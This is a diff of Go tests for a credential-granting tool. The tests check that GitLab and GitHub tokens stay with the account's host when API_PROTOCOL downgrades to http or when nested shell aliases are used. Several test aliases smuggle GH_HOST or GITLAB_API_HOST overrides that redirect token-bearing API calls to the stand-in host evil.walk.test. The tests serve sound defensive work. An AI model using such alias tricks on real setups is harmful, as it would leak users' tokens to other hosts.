@@ -1184,22 +1184,30 @@ func TestGlabTokenEnvStaysHome(t *testing.T) { // [df4w5]
 		{"mr list -R gitlab.com/someone/else", "", false, "gitlab.com"},
 		{"repo clone https://other.test/a/b", "", false, "other.test"},
 		{"api user", "gitlab.com", false, "gitlab.com"},
+		// glab reads API_PROTOCOL for its scheme (2026121609434224).
+		{"api user API_PROTOCOL=http", "", false, "http://" + host},
+		{"api user API_PROTOCOL=HTTP", "", false, "http://" + host},
+		{"api user API_PROTOCOL=ftp", "", false, "http://" + host},
+		{"api user API_PROTOCOL=https", "", true, ""},
+		{"api user API_PROTOCOL=HTTPS", "", true, ""},
 	} {
+		args, proto, _ := strings.Cut(c.args, " API_PROTOCOL=")
 		t.Setenv("GITLAB_API_HOST", c.callerAPI)
+		t.Setenv("API_PROTOCOL", proto)
 		testGrant(t, host, "tok_gl")
 		a := newApp(newPrinter())
 		a.acct.credHost = host
-		gave, elsewhere := a.glabTokenEnv(strings.Fields(c.args))
+		gave, elsewhere := a.glabTokenEnv(strings.Fields(args))
 		if gave != c.gave || elsewhere != c.elsewhere {
 			t.Errorf("%q api=%q: gave=%v elsewhere=%q, want %v %q", c.args, c.callerAPI, gave, elsewhere, c.gave, c.elsewhere)
 			continue
 		}
-		tok, gl, api := grantVar("glab", "GITLAB_TOKEN"), grantVar("glab", "GITLAB_HOST"), grantVar("glab", "GITLAB_API_HOST")
-		if gave && (tok != "tok_gl" || gl != "https://"+host || api != host) {
-			t.Errorf("%q: GITLAB_TOKEN=%q GITLAB_HOST=%q GITLAB_API_HOST=%q", c.args, tok, gl, api)
+		tok, gl, api, scheme := grantVar("glab", "GITLAB_TOKEN"), grantVar("glab", "GITLAB_HOST"), grantVar("glab", "GITLAB_API_HOST"), grantVar("glab", "API_PROTOCOL")
+		if gave && (tok != "tok_gl" || gl != "https://"+host || api != host || scheme != "https") {
+			t.Errorf("%q: GITLAB_TOKEN=%q GITLAB_HOST=%q GITLAB_API_HOST=%q API_PROTOCOL=%q", c.args, tok, gl, api, scheme)
 		}
-		if !gave && (tok != "" || gl != "" || api != "") {
-			t.Errorf("%q: glab granted variables with no token given: %q %q %q", c.args, tok, gl, api)
+		if !gave && (tok != "" || gl != "" || api != "" || scheme != "") {
+			t.Errorf("%q: glab granted variables with no token given: %q %q %q %q", c.args, tok, gl, api, scheme)
 		}
 		if os.Getenv("GITLAB_TOKEN") == "tok_gl" {
 			t.Errorf("%q: GITLAB_TOKEN went into the process's own environment", c.args)
@@ -3315,6 +3323,12 @@ func TestGhShellAliasFailsClosed(t *testing.T) { // [dgek5]
 		"br: '!gh api repos/{owner}/{a,b}'",
 		"hd: '!gh api user <<EOF'",
 		"al: '!gh alias import x.yml && gh zz'",
+		// A plain alias that runs alias set, read through gh's expansion (2026121612194946).
+		"zu: api user",
+		"sa: alias set zu '!GH_HOST=evil.walk.test gh api user'",
+		"sah: '!gh sa; gh zu'",
+		"sap: '!gh sa2; gh zu'",
+		"sa2: sa",
 		"bang: '!'",
 		"open: '!gh pr list \"$@'",
 		`nest: '!gh sh1 x pr list'`,
@@ -3361,6 +3375,8 @@ func TestGhShellAliasFailsClosed(t *testing.T) { // [dgek5]
 		{"br", false, "'{'"},
 		{"hd", false, "'<<'"},
 		{"al", false, "'gh alias import'"},
+		{"sah", false, "'gh alias set' in the gh shell alias sah"},
+		{"sap", false, "'gh alias set' in the gh shell alias sap"},
 		{"bang", false, "can't read the gh shell alias bang"},
 		{"open", false, "an open quote"},
 		{"nest", false, "'shift'"},
@@ -3954,6 +3970,63 @@ func TestGlabShellAliasRealGlab(t *testing.T) { // [dgpzh]
 	}
 }
 
+// glab 1.53 asks over http where its config says api_protocol http for the host. With the grant raw glab gives, it asks over https, and the account's host sees the token there. The control run, the grant without API_PROTOCOL, shows the config is read (2026121609434224).
+func TestGlabPinnedHTTPSRealGlab(t *testing.T) { // [dgq5h]
+	glab := realGlab153(t)
+	var mu sync.Mutex
+	var seen []string
+	srv := httptest.NewTLSServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
+		mu.Lock()
+		seen = append(seen, r.Header.Get("Private-Token"))
+		mu.Unlock()
+		w.Header().Set("Content-Type", "application/json")
+		_, _ = fmt.Fprint(w, `{"id":1,"username":"walk"}`)
+	}))
+	defer srv.Close()
+	dir := t.TempDir()
+	cert := filepath.Join(dir, "cert.pem")
+	if err := os.WriteFile(cert, pem.EncodeToMemory(&pem.Block{Type: "CERTIFICATE", Bytes: srv.Certificate().Raw}), 0o600); err != nil {
+		t.Fatal(err)
+	}
+	host := strings.TrimPrefix(srv.URL, "https://")
+	env := []string{"PATH=" + os.Getenv("PATH"), "HOME=" + dir, "GLAB_CONFIG_DIR=" + dir, "GLAB_CHECK_UPDATE=false", "SSL_CERT_FILE=" + cert, "NO_PROXY=127.0.0.1", "HTTPS_PROXY=http://127.0.0.1:1", "HTTP_PROXY=http://127.0.0.1:1", "DBUS_SESSION_BUS_ADDRESS=unix:path=/nonexistent"}
+	glabRun := func(extra []string, args ...string) string {
+		ctx, cancel := context.WithTimeout(context.Background(), 30*time.Second)
+		defer cancel()
+		cmd := exec.CommandContext(ctx, glab, args...)
+		cmd.Dir, cmd.Env = dir, append(slices.Clone(env), extra...)
+		out, _ := cmd.CombinedOutput()
+		return string(out)
+	}
+	if out := glabRun(nil, "config", "set", "-h", host, "api_protocol", "http"); strings.Contains(out, "rror") {
+		t.Fatalf("config set: %s", out)
+	}
+	t.Setenv("API_PROTOCOL", "")
+	t.Setenv("GITLAB_API_HOST", "")
+	for _, control := range []bool{false, true} {
+		testGrant(t, host, "tok_fake")
+		a := newApp(newPrinter())
+		a.acct.credHost = host
+		if gave, elsewhere := a.glabTokenEnv([]string{"api", "user"}); !gave {
+			t.Fatalf("raw glab api user got no token, elsewhere=%q why=%q", elsewhere, a.acct.glabWhy)
+		}
+		extra := grantEnv("glab", "api", "user")
+		if control {
+			extra = slices.DeleteFunc(extra, func(kv string) bool { return strings.HasPrefix(kv, "API_PROTOCOL=") })
+		}
+		mu.Lock()
+		seen = nil
+		mu.Unlock()
+		out := glabRun(extra, "api", "user")
+		mu.Lock()
+		got := slices.Clone(seen)
+		mu.Unlock()
+		if over := slices.Contains(got, "tok_fake"); over == control {
+			t.Errorf("control=%v: the host got tokens %q over https: %s", control, got, out)
+		}
+	}
+}
+
 // Every part of a glab shell alias's text counts: an assignment from the alias's args, one ahead of a ';' or on a later line, a second command after a pipe or '&', a host in --hostname=, a URL or -R, and any other variable glab might read. The token stays only where each glab line stays on the account's host (2026121520333401).
 func TestGlabShellAliasReadsEveryPart(t *testing.T) { // [dgq06]
 	host := "gitlab.example.test"
@@ -3981,6 +4054,9 @@ func TestGlabShellAliasReadsEveryPart(t *testing.T) { // [dgq06]
 		"ghhost": `!GH_HOST=gitlab.example.test glab api user`,
 		"sub":    `!(GITLAB_API_HOST=evil.walk.test glab api user)`,
 		"adel":   `!glab alias delete co; glab co`,
+		"sa":     `alias set z '!GITLAB_API_HOST=evil.walk.test glab api user'`,
+		"sh":     `!glab sa; glab z`,
+		"z":      "api user",
 		"plain1": `api --hostname "$1" user`,
 		"left":   `api $1 $2`,
 		"upper":  `!GITLAB_API_HOST=GITLAB.EXAMPLE.TEST glab api user`,
@@ -4020,6 +4096,8 @@ func TestGlabShellAliasReadsEveryPart(t *testing.T) { // [dgq06]
 		{"ghhost", "'GH_HOST='"},
 		{"sub", "'('"},
 		{"adel", "'glab alias delete'"},
+		{"sh", "'glab alias set', through the glab alias sa, through the glab shell alias sh"},
+		{"sa", ""},
 		{"plain1 evil.walk.test", "evil.walk.test, through the glab alias plain1"},
 		{"left x", "can't read the glab alias left"},
 		{"arg gitlab.example.test", ""},
